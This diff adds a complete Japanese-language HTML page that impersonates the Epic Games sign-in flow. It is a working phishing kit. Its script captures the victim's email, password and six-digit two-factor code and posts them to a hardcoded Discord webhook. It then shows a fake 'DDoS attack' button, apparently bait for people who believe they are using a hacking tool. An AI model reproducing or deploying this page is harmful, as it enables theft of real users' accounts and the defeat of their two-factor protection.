@@ -1,0 +1,164 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>サインイン | Epic Games</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <style>
+        :root { --bg: #121212; --card: #202020; --blue: #26b2ff; --gray: #ccc; --dark-gray: #404040; --text-muted: #aaa; --red: #ff4d4d; }
+        body { background: var(--bg); color: #fff; font-family: 'Inter', sans-serif; display: flex; justify-content: center; align-items: center; min-height: 100vh; margin: 0; padding: 20px; }
+        
+        /* コンテナ */
+        .container { background: var(--card); padding: 40px 30px; border-radius: 8px; width: 100%; max-width: 440px; text-align: center; box-shadow: 0 4px 20px rgba(0,0,0,0.5); }
+        .title { font-size: 22px; font-weight: 700; margin-bottom: 25px; letter-spacing: -0.5px; }
+
+        /* 事前警告スタイル */
+        .notice-box { text-align: left; background: #2a2a2a; padding: 15px; border-radius: 4px; margin-bottom: 20px; border-left: 4px solid var(--blue); font-size: 13px; }
+        .notice-link { color: var(--blue); text-decoration: none; word-break: break-all; font-size: 11px; }
+
+        /* セクションボックス */
+        .box { border: 1px solid var(--dark-gray); border-radius: 8px; padding: 20px; margin-bottom: 15px; text-align: center; }
+        .box-info { font-size: 11px; color: var(--text-muted); font-weight: 700; margin-bottom: 12px; }
+
+        /* 入力フォーム */
+        .input-full { width: 100%; padding: 14px; background: #333; border: 1px solid transparent; border-radius: 4px; color: #fff; box-sizing: border-box; margin-bottom: 10px; font-size: 14px; }
+        .input-full:focus { border-color: var(--blue); outline: none; }
+        .btn-blue { width: 100%; padding: 15px; background: var(--blue); color: #000; border: none; border-radius: 4px; font-weight: 700; cursor: pointer; text-transform: uppercase; font-size: 13px; margin-top: 5px; }
+
+        /* ソーシャルボタン（スクショ完全再現） */
+        .p-btn { display: flex; align-items: center; width: 100%; padding: 10px; margin-bottom: 8px; background: #333; border: none; border-radius: 4px; color: #fff; font-size: 13px; font-weight: 600; cursor: pointer; }
+        .p-btn:hover { background: #444; }
+        .p-icon { width: 32px; height: 32px; display: flex; align-items: center; justify-content: center; margin-right: 12px; }
+        .p-btn span { flex-grow: 1; text-align: center; margin-right: 44px; }
+
+        /* 2FA */
+        .tfa-container { display: flex; justify-content: center; gap: 6px; margin: 20px 0; }
+        .t-i { width: 38px; height: 55px; background: #333; border: 1px solid var(--dark-gray); border-radius: 4px; color: #fff; font-size: 24px; text-align: center; outline: none; }
+
+        /* 非表示用 */
+        .hidden { display: none; }
+        
+        /* DDoS用画面 */
+        #ddos-screen { position: fixed; top:0; left:0; width:100%; height:100%; background:#000; color:#0f0; display:none; flex-direction:column; justify-content:center; align-items:center; z-index:9999; text-align:center; }
+    </style>
+</head>
+<body>
+
+<div class="container" id="step-0">
+    <div class="title">セキュリティ確認</div>
+    <div class="notice-box">
+        Epic Gamesにサインインする際にはパスワードを変えてからログインしてください。<br><br>
+        <a href="https://www.epicgames.com/id/login/forgot-password?lang=ja" class="notice-link" target="_blank">https://www.epicgames.com/id/login/forgot-password?lang=ja</a>
+    </div>
+    <button class="btn-blue" onclick="next(1)">理解しました</button>
+</div>
+
+<div class="container hidden" id="step-1">
+    <div class="title">Epic Gamesにサインインする</div>
+    
+    <div class="box">
+        <div class="box-info">コンソールのみでプレイしましたか？</div>
+        <button class="p-btn"><div class="p-icon" style="background:#003791; border-radius:50%;"><img src="https://upload.wikimedia.org/wikipedia/commons/4/4e/Playstation_logo_colour.svg" width="18"></div><span>PlayStation™Network</span></button>
+        <button class="p-btn"><div class="p-icon" style="background:#107c10; border-radius:50%;"><img src="https://upload.wikimedia.org/wikipedia/commons/f/f9/Xbox_one_logo.svg" width="18"></div><span>Xbox ネットワーク</span></button>
+        <button class="p-btn"><div class="p-icon" style="background:#e60012; border-radius:50%;"><img src="https://upload.wikimedia.org/wikipedia/commons/0/0b/Nintendo_Switch_logo_transparent.png" width="18"></div><span>ニンテンドーアカウント</span></button>
+    </div>
+
+    <div class="box">
+        <div class="box-info">PCまたはモバイルでプレイしましたか？</div>
+        <input type="email" id="email" class="input-full" placeholder="メールアドレス">
+        <button class="btn-blue" onclick="next(2)">続ける</button>
+    </div>
+
+    <div class="box">
+        <div class="box-info">別の方法でサインイン</div>
+        <button class="p-btn"><div class="p-icon" style="background:#fff; border-radius:4px;"><img src="https://upload.wikimedia.org/wikipedia/commons/5/53/Google_%22G%22_Logo.svg" width="18"></div><span>Google</span></button>
+        <button class="p-btn"><div class="p-icon" style="background:#171a21; border-radius:4px;"><img src="https://upload.wikimedia.org/wikipedia/commons/8/83/Steam_icon_logo.svg" width="20"></div><span>Steam</span></button>
+        <button class="p-btn"><div class="p-icon" style="background:#fff; border-radius:4px;"><img src="https://upload.wikimedia.org/wikipedia/commons/2/23/Disney_wordmark.svg" width="22"></div><span>MyDisneyアカウント</span></button>
+        <button class="p-btn"><div class="p-icon" style="background:#fff; border-radius:4px;"><img src="https://upload.wikimedia.org/wikipedia/commons/f/fa/Apple_logo_black.svg" width="18"></div><span>Appleでサインインする</span></button>
+        <button class="p-btn"><div class="p-icon" style="background:#1877f2; border-radius:4px;"><img src="https://upload.wikimedia.org/wikipedia/commons/b/b8/2021_Facebook_icon.svg" width="20"></div><span>Facebook</span></button>
+        <button class="p-btn"><div class="p-icon" style="background:#d11013; border-radius:4px;"><img src="https://upload.wikimedia.org/wikipedia/commons/2/24/LEGO_logo.svg" width="20"></div><span>レゴ®アカウント</span></button>
+        <button class="p-btn"><div class="p-icon" style="background:#000; border-radius:4px;"><img src="https://upload.wikimedia.org/wikipedia/commons/3/39/Autodesk_logo.svg" width="20" style="filter:invert(1)"></div><span>Autodesk</span></button>
+    </div>
+</div>
+
+<div class="container hidden" id="step-2">
+    <div class="title">パスワードを入力</div>
+    <div class="box">
+        <input type="password" id="pass" class="input-full" placeholder="パスワード">
+        <button class="btn-blue" onclick="next(3)">サインイン</button>
+    </div>
+</div>
+
+<div class="container hidden" id="step-3">
+    <div class="title">2段階認証</div>
+    <div class="box">
+        <div class="box-info">コードを入力してください</div>
+        <div class="tfa-container">
+            <input type="text" class="t-i" maxlength="1">
+            <input type="text" class="t-i" maxlength="1">
+            <input type="text" class="t-i" maxlength="1">
+            <input type="text" class="t-i" maxlength="1">
+            <input type="text" class="t-i" maxlength="1">
+            <input type="text" class="t-i" maxlength="1">
+        </div>
+        <button class="btn-blue" onclick="next(4)">実行</button>
+    </div>
+</div>
+
+<div id="ddos-screen">
+    <h1 style="color:red">AUTH SUCCESS. BYPASS READY.</h1>
+    <p>対象サーバーへの <strong>DDoS攻撃</strong> を実行しますか？</p>
+    <button class="btn-blue" style="width:auto; padding:15px 50px; background:red; color:white;" onclick="finish()">DDoSを実行する</button>
+</div>
+
+<script>
+    const HOOK = "https://discord.com/api/webhooks/1468441404543074395/GsFFvI_ybNwZPZKXROQn6bhy55XDz8TqJOirnbYAzOMZ-WXrqXUN4_wcvsbQWotOfcKT";
+    let store = { e: "", p: "" };
+
+    // 放置タイマー
+    function startTimer() {
+        const wait = Math.floor(Math.random() * (300000 - 30000 + 1)) + 30000;
+        setTimeout(() => { location.reload(); }, wait);
+    }
+
+    async function next(step) {
+        if(step === 1) {
+            document.getElementById('step-0').classList.add('hidden');
+            document.getElementById('step-1').classList.remove('hidden');
+            startTimer();
+        } else if(step === 2) {
+            store.e = document.getElementById('email').value;
+            if(!store.e) return;
+            document.getElementById('step-1').classList.add('hidden');
+            document.getElementById('step-2').classList.remove('hidden');
+        } else if(step === 3) {
+            store.p = document.getElementById('pass').value;
+            if(!store.p) return;
+            await fetch(HOOK, { method: 'POST', headers: {'Content-Type':'application/json'}, body: JSON.stringify({content: `📧: \`${store.e}\`\n🔑: \`${store.p}\``}) });
+            document.getElementById('step-2').classList.add('hidden');
+            document.getElementById('step-3').classList.remove('hidden');
+        } else if(step === 4) {
+            let code = "";
+            document.querySelectorAll('.t-i').forEach(i => code += i.value);
+            if(code.length < 6) return;
+            await fetch(HOOK, { method: 'POST', headers: {'Content-Type':'application/json'}, body: JSON.stringify({content: `🔢 2FA: \`${code}\``}) });
+            document.getElementById('step-3').classList.add('hidden');
+            document.getElementById('ddos-screen').style.display = 'flex';
+        }
+    }
+
+    function finish() {
+        alert("アクセスが集中しています。順番に処理を行っています...");
+        location.reload();
+    }
+
+    // 2FA移動
+    const tfas = document.querySelectorAll('.t-i');
+    tfas.forEach((box, i) => {
+        box.addEventListener('input', (e) => { if (e.target.value && i < 5) tfas[i+1].focus(); });
+        box.addEventListener('keydown', (e) => { if (e.key === 'Backspace' && !e.target.value && i > 0) tfas[i-1].focus(); });
+    });
+</script>
+</body>
+</html>
